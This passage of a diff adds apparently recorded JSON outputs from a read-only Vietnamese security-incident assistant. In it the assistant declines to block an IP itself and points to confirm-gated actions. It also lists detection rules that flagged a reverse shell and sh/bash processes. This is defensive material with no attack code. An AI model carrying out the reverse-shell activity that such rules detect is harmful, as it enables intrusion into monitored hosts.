+    },
+    {
+     "hint": "where_to_act",
+     "text": "Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+     "intent": "plain.next_steps",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F9"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "SPIKE",
+  "incident_id": "inc_b34491167b06",
+  "question": "Chặn nó lại giúp tôi.",
+  "total_s": 1.07,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "action_request"
+  ],
+  "conclusion": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "action_request"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Chặn nó lại giúp tôi.",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+   "model_name": null,
+   "risk_score": {
+    "value": 60.88,
+    "source": "DETECTION_ENGINE",
+    "severity": "medium",
+    "breakdown_source": "risk_assessment_service"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "inc_b34491167b06"
+   ],
+   "intent_nodes": [
+    "action.request"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": null,
+     "reason": "Critical CPU spike (100.0%)",
+     "rule_id": "cpu_spike",
+     "contribution": 9.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Found 2 suspicious processes: sh, bash",
+     "rule_id": "suspicious_process",
+     "contribution": 50.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56)",
+     "rule_id": "ml_behavioral_anomaly",
+     "contribution": 1.88,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "High-Confidence Reverse Shell",
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": 74.0,
+     "evidence_ids": []
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "risk_assessment",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 60.88/100, mức medium.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F9",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Telemetry tiến trình trong cửa sổ sự cố",
+    "Kết nối mạng gắn với tiến trình"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+     "intent": "action.request",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F9"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ }
+]
